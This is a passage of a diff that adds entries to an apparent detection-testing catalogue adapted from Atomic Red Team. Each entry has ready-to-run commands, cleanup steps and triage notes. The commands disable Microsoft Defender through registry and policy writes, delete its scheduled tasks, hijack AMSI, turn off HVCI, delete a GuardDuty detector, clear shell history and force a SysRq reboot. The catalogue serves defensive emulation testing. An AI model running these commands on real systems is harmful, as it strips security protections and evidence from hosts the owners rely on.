+      verify: if (@((Get-MpPreference).ExclusionPath) -contains "SIMTEST") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Exclusion changes show in 5007 and in HKLM\SOFTWARE\Microsoft\Windows
+        Defender\Exclusions. wmic.exe calling MSFT_MpPreference.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 1387a107-343b-4a71-9c41-cd2157ff487f
+    name: Defender scheduled tasks deleted
+    description: Deletes Defender's four scheduled tasks (scheduled scan, cleanup, verification and cache maintenance),
+      so periodic scans stop.
+    source:
+      type: art
+      art_guid: 4b841aa1-0d05-4b32-bbe7-7564346e7c76
+      art_name: Delete Windows Defender Scheduled Tasks
+      changes: Each task is exported to XML inside the test (ART does this in a prerequisite, and its execute step
+        deletes nothing if the prerequisite was skipped); only tasks that existed are deleted and recreated; success
+        checks they are gone; cleanup checks they are back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $dir = "$env:TEMP\simtest-deftasks"
+        New-Item -ItemType Directory -Force -Path $dir | Out-Null
+        $names = "Windows Defender Scheduled Scan", "Windows Defender Cleanup", "Windows Defender Verification", "Windows Defender Cache Maintenance"
+        $found = 0
+        foreach ($n in $names) {
+            $xml = schtasks /query /xml /tn "\Microsoft\Windows\Windows Defender\$n" 2>$null
+            if ($LASTEXITCODE -eq 0) { $xml | Set-Content -Path "$dir\$n.xml" -Encoding Unicode; $found++ }
+        }
+        if ($found -eq 0) { Write-Error "no Defender scheduled tasks found"; exit 1 }
+        foreach ($f in Get-ChildItem $dir -Filter *.xml) { schtasks /delete /tn "\Microsoft\Windows\Windows Defender\$($f.BaseName)" /f | Out-Null }
+        foreach ($f in Get-ChildItem $dir -Filter *.xml) { schtasks /query /tn "\Microsoft\Windows\Windows Defender\$($f.BaseName)" 2>$null | Out-Null; if ($LASTEXITCODE -eq 0) { Write-Error "$($f.BaseName) still exists"; exit 1 } }
+    success_criteria: The Defender tasks that existed are deleted.
+    cleanup:
+      shell: powershell
+      command: |
+        $dir = "$env:TEMP\simtest-deftasks"
+        if (Test-Path $dir) { foreach ($f in Get-ChildItem $dir -Filter *.xml) { schtasks /create /xml $f.FullName /tn "\Microsoft\Windows\Windows Defender\$($f.BaseName)" /f | Out-Null } }
+      verify: |
+        $dir = "$env:TEMP\simtest-deftasks"
+        if (-not (Test-Path $dir)) { exit 0 }
+        foreach ($f in Get-ChildItem $dir -Filter *.xml) { schtasks /query /tn "\Microsoft\Windows\Windows Defender\$($f.BaseName)" 2>$null | Out-Null; if ($LASTEXITCODE -ne 0) { exit 1 } }
+        Remove-Item $dir -Recurse -Force
+        exit 0
+    analyst_notes:
+      triage: Task deletion events (Security 4699; TaskScheduler 141) for \Microsoft\Windows\Windows Defender tasks.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f50d27a2-4cb6-4990-b18a-cc9c2ca6795f
+    name: Shell history cleared with history -c
+    description: Runs history -c, which clears the in-memory history of the current shell. In the runner's non-interactive
+      shell there is no history, so this only produces the command for detections; on an interactive shell it would
+      discard the session's history.
+    source:
+      type: art
+      art_guid: 23b88394-091b-4968-a42d-fb8076992443
+      art_name: Clear History
+      changes: The exit code is the success check; nothing on disk changes, so nothing is cleaned up.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: bash
+      command: |
+        history -c
+    success_criteria: history -c runs without errors.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: history -c in shell telemetry (auditd execve of the shell builtin is not visible; EDR command-line capture
+        or bash PROMPT_COMMAND logging).
+      false_positives: Users tidying their own sessions.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 5ed36bae-70a0-490e-935c-499987581601
+    name: Shell history recording suspended with set +o history
+    description: Turns history recording off for the current shell with set +o history. In the runner's non-interactive
+      shell this has no lasting effect; it only produces the command for detections.
+    source:
+      type: art
+      art_guid: 94f6a1c9-aae7-46a4-9083-2bb1f5768ec4
+      art_name: Suspend History
+      changes: Runs in bash, where the history option exists (ART's sh may not have it); the exit code is the success
+        check; the change ends with the shell.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: bash
+      command: |
+        set +o history
+    success_criteria: set +o history runs without errors.
+    cleanup:
+      shell: bash
+      command: 'true'
+    analyst_notes:
+      triage: set +o history in EDR command-line capture.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 63f40b54-440c-43aa-84cd-28bc4e456364
+    name: Linux host rebooted through the magic SysRq trigger (guided)
+    description: 'Enables the kernel''s SysRq interface and writes b to /proc/sysrq-trigger, which reboots the host
+      immediately without syncing disks or stopping services, as wipers do. This is a guided test: the runner cannot
+      drive it because the host restarts mid-test.'
+    source:
+      type: art
+      art_guid: 6d6d3154-1a52-4d1a-9d51-92ab8148b32e
+      art_name: Reboot Linux Host via Kernel System Request
+      changes: Converted to a guided (manual) test, because the host reboots immediately and the runner would lose
+        its connection; the steps record the SysRq setting so it can be put back after the reboot.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: true
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: manual
+      command: |-
+        1. On a lab host you can afford to hard-reboot, note the current value: cat /proc/sys/kernel/sysrq
+        2. As root run: echo 1 > /proc/sys/kernel/sysrq ; echo b > /proc/sysrq-trigger
+        3. The host reboots at once. When it is back, set /proc/sys/kernel/sysrq to the value you noted (it usually resets on reboot).
+        Press Enter when it has rebooted, b if something blocked it, or s to skip.
+    success_criteria: The host reboots immediately.
+    cleanup:
+      shell: manual
+      command: echo After the reboot, check /proc/sys/kernel/sysrq has its original value and set it back if not.
+    analyst_notes:
+      triage: Writes to /proc/sysrq-trigger (auditd file watch); unexpected reboots with no shutdown records in the
+        journal.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 6fd5e554-81c9-4dc0-b5c6-00fcee5cf269
+    name: Page cache dropped through /proc/sys/vm/drop_caches
+    description: Writes 3 to /proc/sys/vm/drop_caches, which drops the page cache, dentries and inodes, removing file
+      contents that memory forensics could recover. Performance drops briefly while the cache refills.
+    source:
+      type: art
+      art_guid: f790927b-ea85-4a16-b7b2-7eb44176a510
+      art_name: Clear Pagging Cache
+      changes: The second write in ART is the same as the first and is dropped; success checks the write and prints
+        free memory before and after; nothing persists, so nothing is cleaned up.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        free || exit 1
+        sync
+        echo 3 > /proc/sys/vm/drop_caches || exit 1
+        free
+    success_criteria: drop_caches is written and free shows the cache shrank.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Writes to /proc/sys/vm/drop_caches (auditd file watch).
+      false_positives: Benchmarking and some tuning scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 92b52c86-9716-46b2-8eb7-220cac11ad16
+    name: Swap turned off with swapoff
+    description: Turns off all swap with swapoff -a, so memory contents are no longer written to disk where forensics
+      could find them.
+    source:
+      type: art
+      art_guid: e74e4c63-6fde-4ad2-9ee8-21c3a1733114
+      art_name: Disable Memory Swap
+      changes: The active swap areas are recorded and turned back on afterwards (ART turns on everything listed in
+        fstab, which may differ); skipped if the swapped-out data would not fit in free memory; success checks no
+        swap is active; cleanup compares the swap list.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: '[ -n "$(swapon --show=NAME --noheadings 2>/dev/null)" ] && [ "$(awk ''/SwapTotal/{t=$2} /SwapFree/{f=$2}
+          /MemAvailable/{a=$2} END{print (t-f < a/2) ? 1 : 0}'' /proc/meminfo)" = 1 ]'
+        shell: sh
+        description: Swap is active and what is swapped out fits comfortably in free memory
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        swapon --show=NAME --noheadings > /var/tmp/simtest-swaps || exit 1
+        [ -s /var/tmp/simtest-swaps ] || { echo "no swap is active" >&2; exit 1; }
+        swapoff -a || exit 1
+        sync
+        [ -z "$(swapon --show=NAME --noheadings)" ] || exit 1
+    success_criteria: No swap area is active.
+    cleanup:
+      shell: bash
+      command: |
+        [ -f /var/tmp/simtest-swaps ] || exit 0
+        while read -r s; do swapon "$s"; done < /var/tmp/simtest-swaps
+      verify: |
+        [ -f /var/tmp/simtest-swaps ] || exit 0
+        swapon --show=NAME --noheadings | sort | cmp -s - <(sort /var/tmp/simtest-swaps) || exit 1
+        rm -f /var/tmp/simtest-swaps
+    analyst_notes:
+      triage: swapoff in auditd execve records.
+      false_positives: Kubernetes nodes and databases disable swap by design.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: c56196c8-4540-414f-bfbd-096214cfcb7b
+    name: Hypervisor-enforced code integrity turned off (HVCI Enabled = 0)
+    description: Sets the HVCI scenario's Enabled value to 0, so memory integrity is off after the next reboot and
+      unsigned or vulnerable kernel drivers can load.
+    source:
+      type: art
+      art_guid: 70bd71e6-eba4-4e00-92f7-617911dbe020
+      art_name: Disable Hypervisor-Enforced Code Integrity (HVCI)
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); ART's prerequisite first turns on virtualization-based security values
+        and its cleanup deletes five values, removing real settings; this version changes only the value the attack
+        changes; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity
+        value: Enabled
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SYSTEM\CurrentControlSet\Control\DeviceGuard\Scenarios\HypervisorEnforcedCodeIntegrity" /v "Enabled" /t REG_DWORD /d 0 /f || exit /b 1
+    success_criteria: 'The registry write succeeds: Enabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes under Control\DeviceGuard (Sysmon 13); Device Guard events at boot.
+      false_positives: Driver compatibility troubleshooting.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 63140c0a-78da-404f-bf29-2ff0cacd1368
+    name: AMSI COM server hijacked in the user's registry
+    description: Registers a non-existent DLL as the in-process server for AMSI's COM class under the user's own Classes
+      key, which takes precedence over the machine registration, so AMSI fails to load in that user's new processes.
+    source:
+      type: art
+      art_guid: 17538258-5699-4ff1-92d1-5ac9b0dc21f5
+      art_name: AMSI Bypass - Override AMSI via COM
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Classes\CLSID\{fdb00e52-a214-4aa1-8fba-4357bb0072ec}\InProcServer32
+        value: ''
+    execute:
+      shell: cmd
+      command: |
+        REG ADD HKCU\Software\Classes\CLSID\{fdb00e52-a214-4aa1-8fba-4357bb0072ec}\InProcServer32 /ve /t REG_SZ /d C:\IDontExist.dll /f || exit /b 1
+    success_criteria: The user's InProcServer32 default value points at C:\IDontExist.dll.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes to HKCU\Software\Classes\CLSID\{fdb00e52-a214-4aa1-8fba-4357bb0072ec} (Sysmon 13); Defender AMSI
+        tamper alerts.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 0efd87c2-a0a2-4e25-a004-47f84e497560
+    name: AWS GuardDuty detector created, suspended and deleted
+    description: Creates a GuardDuty detector, suspends it and deletes it, as attackers do to stop threat detection
+      in an account. Use a lab account.
+    source:
+      type: art
+      art_guid: 11e65d8d-e7e4-470e-a3ff-82bc56ad938e
+      art_name: AWS - GuardDuty Suspension or Deletion
+      changes: Uses the AWS CLI's --query instead of grep -P (missing on macOS); skipped if a detector already exists
+        in the region, so a real one is never touched; success checks the detector is gone; cleanup removes a leftover
+        detector.
+    platforms:
+      - aws
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      region:
+        description: AWS region.
+        type: string
+        default: us-east-1
+    dependencies:
+      - check: command -v aws >/dev/null 2>&1 && aws sts get-caller-identity >/dev/null 2>&1
+        shell: bash
+        description: The AWS CLI is installed and signed in to a lab account
+      - check: '[ -z "$(aws guardduty list-detectors --region "#{region}" --query DetectorIds --output text)" ]'
+        shell: bash
+        description: No GuardDuty detector exists in the region yet (the test never touches a real one)
+    execute:
+      shell: bash
+      command: |
+        detectorId=$(aws guardduty create-detector --enable --region "#{region}" --query DetectorId --output text) || exit 1
+        aws guardduty update-detector --no-enable --detector-id "$detectorId" --region "#{region}" || exit 1
+        aws guardduty delete-detector --detector-id "$detectorId" --region "#{region}" || exit 1
+        [ -z "$(aws guardduty list-detectors --region "#{region}" --query DetectorIds --output text)" ] || exit 1
+    success_criteria: The detector is created, suspended and deleted.
+    cleanup:
+      shell: bash
+      command: for d in $(aws guardduty list-detectors --region "#{region}" --query DetectorIds --output text); do
+        aws guardduty delete-detector --detector-id "$d" --region "#{region}"; done; true
+      verify: '[ -z "$(aws guardduty list-detectors --region "#{region}" --query DetectorIds --output text)" ]'
+    analyst_notes:
+      triage: CloudTrail UpdateDetector (Enable false) and DeleteDetector events.
+      false_positives: None expected outside account decommissioning.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 60be0f37-2de1-417b-a204-1bde955991a0
+    name: Defender for Endpoint real-time protection turned off on Linux or macOS
+    description: Turns off Microsoft Defender for Endpoint's real-time protection with mdatp config. With tamper protection
+      on, mdatp refuses.
+    source:
+      type: art
+      art_guid: 40074085-dbc8-492b-90a3-11bcfc52fda8
+      art_name: Tamper with Defender ATP on Linux/MacOS
+      changes: The previous setting is recorded and put back; skipped where mdatp is not installed; success reads
+        the setting back; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: command -v mdatp >/dev/null 2>&1
+        shell: sh
+        description: Microsoft Defender for Endpoint (mdatp) is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        mdatp health --field real_time_protection_enabled > /var/tmp/simtest-mdatp-rtp || exit 1
+        sudo mdatp config real-time-protection --value disabled || exit 1
+        mdatp health --field real_time_protection_enabled | grep -q false || exit 1
+    success_criteria: real_time_protection_enabled reads false.
+    cleanup:
+      shell: sh
+      command: grep -q true /var/tmp/simtest-mdatp-rtp 2>/dev/null && sudo mdatp config real-time-protection --value
+        enabled; true
+      verify: |
+        [ -f /var/tmp/simtest-mdatp-rtp ] || exit 0
+        grep -q true /var/tmp/simtest-mdatp-rtp && { mdatp health --field real_time_protection_enabled | grep -q true || exit 1; }
+        rm -f /var/tmp/simtest-mdatp-rtp
+    analyst_notes:
+      triage: mdatp config changes (Defender for Endpoint timeline; tamper alerts).
+      false_positives: Administrators troubleshooting performance.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: c0a84d88-b739-43a6-8a5e-c598dc307703
+    name: Defender turned off through many policy values (reg.exe)
+    description: Writes eighteen Defender policy and setting values with reg.exe that together turn off real-time
+      protection, cloud protection, sample submission, PUA protection and tamper protection. Tamper Protection makes
+      Defender ignore most of them.
+    source:
+      type: art
+      art_guid: 1f6743da-6ecc-4a93-b03f-dc357e4b313f
+      art_name: Tamper with Windows Defender Registry - Reg.exe
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); ART hides every error with >NUL 2>nul, so a refused write looked like
+        success; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender
+        value: DisableAntiSpyware
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender
+        value: DisableAntiVirus
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableBehaviorMonitoring
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableIntrusionPreventionSystem
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableIOAVProtection
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableOnAccessProtection
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableRealtimeMonitoring
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableRoutinelyTakingAction
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableScanOnRealtimeEnable
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableScriptScanning
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting
+        value: DisableEnhancedNotifications
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet
+        value: DisableBlockAtFirstSeen
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet
+        value: SpynetReporting
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\MpEngine
+        value: MpEnablePus
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\App and Browser protection
+        value: DisallowExploitProtectionOverride
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender\Features
+        value: TamperProtection
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender\Spynet
+        value: SubmitSamplesConsent
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender
+        value: PUAProtection
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v "DisableAntiSpyware" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v "DisableAntiVirus" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableBehaviorMonitoring" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableIntrusionPreventionSystem" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableIOAVProtection" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableOnAccessProtection" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableRealtimeMonitoring" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableRoutinelyTakingAction" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableScanOnRealtimeEnable" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection" /v "DisableScriptScanning" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting" /v "DisableEnhancedNotifications" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet" /v "DisableBlockAtFirstSeen" /t REG_DWORD /d "1" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet" /v "SpynetReporting" /t REG_DWORD /d "0" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\MpEngine" /v "MpEnablePus" /t REG_DWORD /d "0" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\App and Browser protection" /v "DisallowExploitProtectionOverride" /t REG_DWORD /d "0" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Features" /v "TamperProtection" /t REG_DWORD /d "0" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Microsoft\Windows Defender\Spynet" /v "SubmitSamplesConsent" /t REG_DWORD /d "0" /f || exit /b 1
+        reg add "HKLM\SOFTWARE\Microsoft\Windows Defender" /v "PUAProtection" /t REG_DWORD /d "0" /f || exit /b 1
+    success_criteria: 'The registry write succeeds: Every value is written.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Bursts of registry writes under Policies\Microsoft\Windows
+        Defender.
+      false_positives: Administrators or management tools changing Defender settings; Group Policy or Intune changes
+        appear as 5007 too.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 9384c88f-65a7-477b-be8c-d00883bb739b
+    name: Defender turned off through many policy values (PowerShell)
+    description: Same as the reg.exe version, written with PowerShell.
+    source:
+      type: art
+      art_guid: a72cfef8-d252-48b3-b292-635d332625c3
+      art_name: Tamper with Windows Defender Registry - Powershell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); missing keys are created (ART's Set-ItemProperty fails without them);
+        the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender
+        value: DisableAntiSpyware
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender
+        value: DisableAntiVirus
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableBehaviorMonitoring
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableIntrusionPreventionSystem
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableIOAVProtection
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableOnAccessProtection
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableRealtimeMonitoring
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableRoutinelyTakingAction
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableScanOnRealtimeEnable
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection
+        value: DisableScriptScanning
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting
+        value: DisableEnhancedNotifications
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet
+        value: DisableBlockAtFirstSeen
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet
+        value: SpynetReporting
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\MpEngine
+        value: MpEnablePus
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\App and Browser protection
+        value: DisallowExploitProtectionOverride
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender\Features
+        value: TamperProtection
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender\Spynet
+        value: SubmitSamplesConsent
+      - key: HKLM\SOFTWARE\Microsoft\Windows Defender
+        value: PUAProtection
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableAntiSpyware" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableAntiVirus" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableBehaviorMonitoring" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableIntrusionPreventionSystem" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableIOAVProtection" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableOnAccessProtection" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableRealtimeMonitoring" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableRoutinelyTakingAction" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableScanOnRealtimeEnable" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableScriptScanning" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Reporting"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableEnhancedNotifications" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisableBlockAtFirstSeen" -Value 1 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\SpyNet"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "SpynetReporting" -Value 0 -Type DWord
